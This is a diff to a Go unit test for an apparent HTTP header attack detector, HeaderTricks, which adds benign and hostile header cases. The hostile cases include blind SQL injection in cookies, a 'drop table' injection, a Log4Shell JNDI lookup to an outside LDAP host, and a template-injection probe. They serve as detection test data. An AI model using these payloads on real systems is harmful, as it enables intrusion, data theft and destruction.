@@ -18,6 +18,8 @@ func TestHeaderTricks(t *testing.T) {
 			"OptanonConsent=isGpcEnabled=0&datestamp=Sun+Dec+27+2026+01%3A15%3A04+GMT%2B1100+(Australian+Eastern+Daylight+Time)&version=202410.1.0",
 			"OptanonConsent=datestamp=Sun%20Dec%2027%202026%2001%3A15%3A04%20GMT%2B1100%20%28Australian%20Eastern%20Daylight%20Time%29",
 			`prefs={"theme":"dark","cups":[1,2,3]}; tz=Australia%2FSydney`,
+			"CookieConsent={stamp:%27aB1+/cd==%27%2Cnecessary:true%2Cstatistics:false%2Cmethod:%27explicit%27%2Cver:1%2Cutc:1798272008626%2Cregion:%27au%27}",
+			"name=O'Brien; note='hello'",
 		},
 		"Referer":             {"https://shop.example/search?q=max(price)'"},
 		"Content-Disposition": {`form-data; filename="Bob's cups.jpg"`, "attachment; filename*=UTF-8''cups.jpg"},
@@ -25,6 +27,8 @@ func TestHeaderTricks(t *testing.T) {
 		"Accept-Language":     {"en-AU,en;q=0.9"},
 		"If-None-Match":       {`W/"5f-18c2a"`},
 		"X-Requested-With":    {"XMLHttpRequest"},
+		"Sec-Ch-Ua":           {`"Chromium";v="146", "Not(A:Brand";v="24"`},
+		"If-Match":            {`W/"datetime'2026-12-27T01%3A15%3A00Z'"`},
 		"Authorization":       {"Bearer it's.a(token)"},
 	} {
 		for _, v := range values {
@@ -37,6 +41,7 @@ func TestHeaderTricks(t *testing.T) {
 	for _, c := range [][2]string{
 		{"Cookie", "lang=en; id=1' and ascii(pw)>64-- -"}, {"Cookie", "lang=en; id=1' and ascii(pw)>96-- -"}, {"Cookie", "id=1%27%20and%20ascii%28pw%29%3E64"},
 		{"Cookie", "id=if(ascii(substring(pw,1,1))>64,1,exp(710))"}, {"Cookie", "id=1%20and%20sleep%285%29"},
+		{"Cookie", "id=x'%20OR%20'1'='1"}, {"Cookie", "id=x'--"}, {"Cookie", "id=x'/**/or/**/1=1"}, {"X-Id", "7') or 1"}, {"X-Id", "7'; drop table cups"},
 		{"User-Agent", "Mozilla/5.0' and sleep(5)#"}, {"X-Forwarded-For", "1' or 1=1"}, {"X-Api-Version", "${jndi:ldap://203.0.113.7/a}"}, {"X-Name", "{{7*7}}"},
 	} {
 		n := HeaderTricks(http.Header{c[0]: {c[1]}})
@@ -47,7 +52,7 @@ func TestHeaderTricks(t *testing.T) {
 	}
 	// What else is in the cookies does not matter, nor how often this is asked.
 	header := func(session string) http.Header {
-		return http.Header{"Cookie": {"session=" + session + "; id=1' or 1=1", "a=b"}, "X-A": {"it's"}, "X-B": {"now()"}, "Accept": {"*/*"}}
+		return http.Header{"Cookie": {"session=" + session + "; id=1' or 1=1", "a=b"}, "X-A": {"7' or 1=1"}, "X-B": {"now()"}, "Accept": {"*/*"}}
 	}
 	for range 20 {
 		if a, b := HeaderTricks(header("one")), HeaderTricks(header("two")); a == 0 || a != b {
